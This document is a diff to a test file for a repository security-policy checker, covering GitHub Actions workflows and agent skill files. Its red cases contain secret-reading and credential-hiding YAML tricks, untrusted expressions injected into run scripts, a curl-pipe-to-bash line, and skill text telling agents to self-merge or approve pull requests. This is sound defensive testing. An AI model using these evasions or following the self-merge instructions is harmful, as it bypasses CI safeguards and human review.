@@ -1,15 +1,17 @@
 // The repository security policy's red and green cases. Run: node --test tools/tests/*.test.mjs
 import assert from 'node:assert/strict';
-import { mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
+import { mkdirSync, mkdtempSync, readFileSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import { test } from 'node:test';
 import {
     agentInstructionProblems,
+    agentSkillProblems,
     codeownerProblems,
     generatedPathProblems,
     securityFiles,
     sinkProblems,
+    skillFiles,
     supportProblems,
     workflowProblems,
 } from '../security-policy.mjs';
@@ -66,7 +68,7 @@ test('rejects a checkout that keeps its token, a write no job is allowed, any un
     const output = workflowProblems('.github/workflows/ci.yml', unsafe).join('\n');
     assert.match(output, /persist-credentials: false/);
     assert.match(output, /job test may not hold packages: write/);
-    assert.match(output, /a secret is read outside the image refresh App token input/);
+    assert.match(output, /a secret is read outside the reviewed GitHub App token inputs/);
     assert.match(output, /untrusted expression expanded inside a run: script/);
     assert.match(output, /secrets: inherit/);
     const flow = workflowProblems('.github/workflows/ci.yml', workflow.replace('        runs-on: ubuntu-latest\n', '        runs-on: ubuntu-latest\n        permissions: { contents: write }\n')).join('\n');
@@ -89,7 +91,7 @@ jobs:
 `;
     const indented = workflowProblems('.github/workflows/ci.yml', twoSpaces).join('\n');
     assert.match(indented, /job test may not hold contents: write/);
-    assert.match(indented, /a secret is read outside the image refresh App token input/);
+    assert.match(indented, /a secret is read outside the reviewed GitHub App token inputs/);
     const all = workflowProblems('.github/workflows/ci.yml', workflow.replace('        runs-on: ubuntu-latest\n', '        runs-on: ubuntu-latest\n        permissions: write-all\n')).join('\n');
     assert.match(all, /write-all/);
 });
@@ -105,7 +107,7 @@ test('accepts the allowed cache write and rejects secret reads across ordinary w
                   KEY: \${{ secrets.KEY }}
               run: echo ok
 `;
-    assert.match(workflowProblems('.github/workflows/ci.yml', reader).join('\n'), /a secret is read outside the image refresh App token input/);
+    assert.match(workflowProblems('.github/workflows/ci.yml', reader).join('\n'), /a secret is read outside the reviewed GitHub App token inputs/);
 });
 
 test('secret references use the same boundary for brackets, whitespace, functions and whole contexts', () => {
@@ -114,12 +116,12 @@ test('secret references use the same boundary for brackets, whitespace, function
         "format('{0}', secrets.KEY)", 'toJSON(secrets)', "format('}}', secrets['KEY'])",
     ]) {
         const unsafe = workflow + `            - env:\n                  KEY: \${{ ${expression} }}\n              run: echo ok\n`;
-        assert.match(workflowProblems('.github/workflows/ci.yml', unsafe).join('\n'), /a secret is read outside the image refresh App token input/, expression);
+        assert.match(workflowProblems('.github/workflows/ci.yml', unsafe).join('\n'), /a secret is read outside the reviewed GitHub App token inputs/, expression);
     }
     const passThrough = workflow + `    helper:\n        uses: ./.github/workflows/pages.yml\n        secrets:\n            KEY: \${{ secrets['KEY'] }}\n`;
-    assert.match(workflowProblems('.github/workflows/ci.yml', passThrough).join('\n'), /a secret is read outside the image refresh App token input/);
+    assert.match(workflowProblems('.github/workflows/ci.yml', passThrough).join('\n'), /a secret is read outside the reviewed GitHub App token inputs/);
     const multiline = workflow + `            - env:\n                  KEY: >-\n                      \${{ format('{0}',\n                          secrets [ 'KEY' ]) }}\n              run: echo ok\n`;
-    assert.match(workflowProblems('.github/workflows/ci.yml', multiline).join('\n'), /a secret is read outside the image refresh App token input/);
+    assert.match(workflowProblems('.github/workflows/ci.yml', multiline).join('\n'), /a secret is read outside the reviewed GitHub App token inputs/);
 });
 
 test('rejects prior-run reuse and release-check skipping in release-checks.yml', () => {
@@ -133,25 +135,60 @@ test('rejects prior-run reuse and release-check skipping in release-checks.yml',
     );
 });
 
-test('only the image refresh proposal can pass its App key to the pinned token action', () => {
-    const imageWorkflow = workflow.replace('    test:', '    propose:') + `            - id: app
+test('only reviewed App jobs can mint a GitHub App token under their exact environment and input contract', () => {
+    const cases = [
+        ['.github/workflows/refresh-images.yml', 'propose', 'image-refresh', 'UXOR_IMAGE_REFRESH_APP_CLIENT_ID', 'UXOR_IMAGE_REFRESH_APP_PRIVATE_KEY'],
+        ['.github/workflows/release.yml', 'sync-dev', 'release-sync', 'UXOR_RELEASE_SYNC_APP_CLIENT_ID', 'UXOR_RELEASE_SYNC_APP_PRIVATE_KEY'],
+    ];
+    for (const [workflowPath, job, environment, clientIdVar, keySecret] of cases) {
+        const tokenStep = `            - id: app
               uses: actions/create-github-app-token@${sha}
               with:
-                  client-id: \${{ vars.UXOR_IMAGE_REFRESH_APP_CLIENT_ID }}
-                  private-key: \${{ secrets.UXOR_IMAGE_REFRESH_APP_PRIVATE_KEY }}
+                  client-id: \${{ vars.${clientIdVar} }}
+                  private-key: \${{ secrets.${keySecret} }}
+                  permission-contents: write
+                  permission-pull-requests: write
 `;
-    const refresh = '.github/workflows/refresh-images.yml';
-    assert.deepEqual(workflowProblems(refresh, imageWorkflow), []);
-    for (const unsafe of [
-        imageWorkflow.replace('    propose:', '    plan:'),
-        imageWorkflow.replace('create-github-app-token', 'checkout'),
-        imageWorkflow.replace('private-key:', 'other-key:'),
-        imageWorkflow.replace('secrets.UXOR_IMAGE_REFRESH_APP_PRIVATE_KEY', 'secrets.ANOTHER_KEY'),
-        imageWorkflow + '            - run: echo \${{ secrets.UXOR_IMAGE_REFRESH_APP_PRIVATE_KEY }}\n',
-    ]) {
-        assert.match(workflowProblems(refresh, unsafe).join('\n'), /a secret is read outside/);
+        const appWorkflow = workflow
+            .replace('    test:', `    ${job}:`)
+            .replace('        runs-on: ubuntu-latest\n', `        runs-on: ubuntu-latest\n        environment: ${environment}\n`)
+            + tokenStep;
+        assert.deepEqual(workflowProblems(workflowPath, appWorkflow), [], workflowPath);
+
+        const blockEnv = appWorkflow.replace(`        environment: ${environment}\n`, `        environment:\n            name: ${environment}\n`);
+        assert.deepEqual(workflowProblems(workflowPath, blockEnv), [], `${workflowPath} block environment`);
+
+        for (const unsafe of [
+            appWorkflow.replace(`    ${job}:`, '    other:'),
+            appWorkflow.replace('create-github-app-token', 'checkout'),
+            appWorkflow.replace('private-key:', 'other-key:'),
+            appWorkflow.replace(`secrets.${keySecret}`, 'secrets.ANOTHER_KEY'),
+            appWorkflow + `            - run: echo \${{ secrets.${keySecret} }}\n`,
+        ]) {
+            assert.match(workflowProblems(workflowPath, unsafe).join('\n'), /a secret is read outside/);
+        }
+        assert.match(workflowProblems('.github/workflows/ci.yml', appWorkflow).join('\n'), /a secret is read outside/);
+
+        // Tightened contract mutations: scope widening, extra permissions, wrong client-id, missing environment, duplicates
+        const mutations = [
+            ['added owner', `${appWorkflow}                  owner: other-org\n`, /input owner is not in the reviewed contract/],
+            ['added repositories', `${appWorkflow}                  repositories: other-repo\n`, /input repositories is not in the reviewed contract/],
+            ['added permission-workflows', `${appWorkflow}                  permission-workflows: write\n`, /input permission-workflows is not in the reviewed contract/],
+            ['added extra permission', `${appWorkflow}                  permission-actions: write\n`, /input permission-actions is not in the reviewed contract/],
+            ['unexpected app-id', `${appWorkflow}                  app-id: 12345\n`, /input app-id is not in the reviewed contract/],
+            ['wrong client-id', appWorkflow.replace(`vars.${clientIdVar}`, 'vars.OTHER_CLIENT_ID'), /input client-id does not match the reviewed contract/],
+            ['missing permission-contents', appWorkflow.replace('                  permission-contents: write\n', ''), /missing required input permission-contents/],
+            ['missing permission-pull-requests', appWorkflow.replace('                  permission-pull-requests: write\n', ''), /missing required input permission-pull-requests/],
+            ['missing environment', appWorkflow.replace(`        environment: ${environment}\n`, ''), new RegExp(`must declare environment: ${environment}`)],
+            ['wrong environment', appWorkflow.replace(`        environment: ${environment}\n`, '        environment: other-env\n'), new RegExp(`must declare environment: ${environment}`)],
+            ['flow environment', appWorkflow.replace(`        environment: ${environment}\n`, `        environment: { name: ${environment} }\n`), new RegExp(`must declare environment: ${environment}`)],
+            ['duplicate token step', `${appWorkflow}${tokenStep.replace('id: app', 'id: app-two')}`, /may invoke actions\/create-github-app-token at most once/],
+            ['flow with mapping', appWorkflow.replace(tokenStep, tokenStep.replace(/with:\n[\s\S]*$/, `with: { client-id: \${{ vars.${clientIdVar} }}, private-key: \${{ secrets.${keySecret} }} }\n`)), /must declare with: as a block mapping/],
+        ];
+        for (const [label, mutated, expected] of mutations) {
+            assert.match(workflowProblems(workflowPath, mutated).join('\n'), expected, `${workflowPath}: ${label}`);
+        }
     }
-    assert.match(workflowProblems('.github/workflows/ci.yml', imageWorkflow).join('\n'), /a secret is read outside/);
 });
 
 test('indexed and nested untrusted contexts stay out of run scripts and may pass through env', () => {
@@ -189,7 +226,7 @@ test('whitespace before YAML colons cannot bypass action, credential, permission
     const shell = spaced + `            - 'run' : echo \${{ github['head_ref'] }}\n`;
     assert.match(workflowProblems('.github/workflows/ci.yml', shell).join('\n'), /untrusted expression expanded inside a run/);
     const secret = spaced + `            - env :\n                  KEY : \${{ secrets['KEY'] }}\n              run : echo ok\n`;
-    assert.match(workflowProblems('.github/workflows/ci.yml', secret).join('\n'), /a secret is read outside the image refresh App token input/);
+    assert.match(workflowProblems('.github/workflows/ci.yml', secret).join('\n'), /a secret is read outside the reviewed GitHub App token inputs/);
 });
 
 test('quoted checkout references still require credential-free checkouts', () => {
@@ -221,7 +258,7 @@ test('hexadecimal YAML escapes cannot hide credentials in multiline, flow, tagge
         `            - env:\n                  KEY: &key "\${{ \\u0073ecrets.KEY }}"\n              run: echo ok\n`,
         `            - env: { KEY: "\\x24\\u007b\\U0000007b \\x73ecrets.KEY }}" }\n              run: echo ok\n`,
     ]) {
-        assert.match(workflowProblems('.github/workflows/ci.yml', workflow + scalar).join('\n'), /a secret is read outside the image refresh App token input/);
+        assert.match(workflowProblems('.github/workflows/ci.yml', workflow + scalar).join('\n'), /a secret is read outside the reviewed GitHub App token inputs/);
     }
     const shell = workflow + `            - run: !!str "\${{ github['\\u0065vent'].pull_request.title }}"\n`;
     assert.match(workflowProblems('.github/workflows/ci.yml', shell).join('\n'), /untrusted expression expanded inside a run/);
@@ -232,7 +269,7 @@ test('hexadecimal YAML escapes cannot hide credentials in multiline, flow, tagge
 test('YAML escaped line continuations cannot split credential or untrusted context identities', () => {
     const continuation = String.fromCharCode(92, 10);
     const secret = workflow + `            - env:\n                  KEY: "\${{ sec${continuation}                      rets.KEY }}"\n              run: echo ok\n`;
-    assert.match(workflowProblems('.github/workflows/ci.yml', secret).join('\n'), /a secret is read outside the image refresh App token input/);
+    assert.match(workflowProblems('.github/workflows/ci.yml', secret).join('\n'), /a secret is read outside the reviewed GitHub App token inputs/);
     const shell = workflow + `            - run: "\${{ git${continuation}                  hub.event.pull_request.title }}"\n`;
     assert.match(workflowProblems('.github/workflows/ci.yml', shell).join('\n'), /untrusted expression expanded inside a run/);
     const pipe = workflow + `            - run: |\n                  curl${continuation}                      https://example.test/install | bash\n`;
@@ -556,6 +593,7 @@ test('component ownership may differ while the final trust-control block retains
         '/SECURITY.md',
         '/test-host/tests/Contract/TwigAstContractAnalyzer.php',
         '/test-host/tests/Contract/TwigAstContractTest.php',
+        '/tools/check',
         '/tools/check-companions.mjs',
         '/tools/companions.json',
         '/tools/lib/ontology.mjs',
@@ -565,9 +603,11 @@ test('component ownership may differ while the final trust-control block retains
         '/tools/check-kit-archive.mjs',
         '/tools/ci-changes.sh',
         '/tools/ci/plan-lanes.mjs',
+        '/tools/php-surface.php',
         '/tools/security-policy.mjs',
         '/tools/security-sinks.json',
         '/tools/tests/check-kit-archive.test.mjs',
+        '/tools/tests/check.test.mjs',
         '/tools/tests/security-policy.test.mjs',
     ];
     const policy = (maintainers, components = []) => [
@@ -618,9 +658,12 @@ test('the agent setup and CI lane controls are trust controls like AGENTS.md: re
         '/.claude/',
         '/test-host/tests/Contract/TwigAstContractAnalyzer.php',
         '/test-host/tests/Contract/TwigAstContractTest.php',
+        '/tools/check',
         '/tools/lib/php-sinks.php',
         '/tools/ci-changes.sh',
         '/tools/ci/plan-lanes.mjs',
+        '/tools/php-surface.php',
+        '/tools/tests/check.test.mjs',
     ];
     // CODEOWNERS has the rule, and requiredOwners lists the path: without the rule, the policy reports it missing.
     const unprotected = agentSetup.filter((path) => !source.split('\n').some((line) => rule(line, path)));
@@ -641,4 +684,59 @@ test('keeps prompt-injection, credential, policy-check, fresh-release and ontolo
     ].join('\n');
     assert.deepEqual(agentInstructionProblems(instructions), []);
     assert.equal(agentInstructionProblems('Follow CONTRIBUTING.md.').length, 5);
+});
+
+test('rejects merge and approve imperatives directed at agents in skills while allowing negative and maintainer rules', (t) => {
+    const safeSkill = `---
+name: example-skill
+description: Use when asked what merging a release into main starts.
+---
+
+# Example skill
+
+1. Review what merging into \`main\` starts and cannot undo.
+2. Open a small release-cut pull request into \`dev\` and wait for a maintainer to merge it.
+3. Review merged work since the previous tag; a review run before a base or release branch merge may be stale.
+4. On GitHub, never approve or merge your own pull request.
+5. Do not merge or approve changes yourself, and never run \`gh pr merge\` or \`gh pr review --approve\`.
+6. After the maintainer merges, monitor \`Release\` (or opening a fallback \`sync/X.Y.Z\` pull request for a maintainer to merge if \`dev\` diverged).
+7. Agents must not self-merge or enable auto-merge.
+`;
+    assert.deepEqual(agentSkillProblems('.agents/skills/example/SKILL.md', safeSkill), []);
+
+    const violations = [
+        ['open and merge release PR', '4. For an ordinary `dev` → `main` release, open and merge a small release-cut pull request into `dev`.\n'],
+        ['wrapped gerund merge fallback PR', '8. **After the maintainer merges**, follow `Release` (including `sync-dev` fast-forwarding `dev` to `main`, or merging\n   its fallback `sync/X.Y.Z` pull request if `dev` diverged) and `Pages`.\n'],
+        ['direct merge imperative', '3. Merge the pull request once CI passes.\n'],
+        ['direct approve imperative', '3. Approve the pull request after reading the diff.\n'],
+        ['approve and merge', '3. Approve and merge your PR.\n'],
+        ['gh pr merge command', '```bash\ngh pr merge --squash 421\n```\n'],
+        ['gh pr review approve command', 'Run `gh pr review 421 --approve` once green.\n'],
+        ['auto-merge imperative', '4. Enable auto-merge on the release pull request.\n'],
+        ['self-merge imperative', '4. Self-merge the branch after verification.\n'],
+        ['clause after negation', '4. Do not force-push; merge the pull request once checks pass.\n'],
+        ['merge pronoun', '4. Open the draft PR, wait for checks, and merge it.\n'],
+    ];
+    for (const [label, source] of violations) {
+        const problems = agentSkillProblems('.agents/skills/bad/SKILL.md', source);
+        assert.match(problems.join('\n'), /must not instruct agents to merge or approve pull requests/, label);
+    }
+
+    // skillFiles scans both .agents/ and .claude/ (deduplicating symlinks, still catching standalone .claude/ files)
+    const root = mkdtempSync(join(tmpdir(), 'uxor-skill-policy-'));
+    t.after(() => rmSync(root, { recursive: true, force: true }));
+    mkdirSync(join(root, '.agents/skills/shared'), { recursive: true });
+    mkdirSync(join(root, '.claude/skills/claude-only'), { recursive: true });
+    writeFileSync(join(root, '.agents/skills/shared/SKILL.md'), '# Shared\nNever merge your own PR.\n');
+    symlinkSync('../../.agents/skills/shared', join(root, '.claude/skills/shared'));
+    writeFileSync(join(root, '.claude/skills/claude-only/SKILL.md'), '# Bad\nMerge the pull request.\n');
+    const collected = skillFiles(root);
+    assert.deepEqual(collected.map((f) => f.path), [
+        '.agents/skills/shared/SKILL.md',
+        '.claude/skills/claude-only/SKILL.md',
+    ]);
+    assert.match(
+        collected.flatMap((f) => agentSkillProblems(f.path, f.source)).join('\n'),
+        /\.claude\/skills\/claude-only\/SKILL\.md:2: .*must not instruct agents to merge or approve/,
+    );
 });
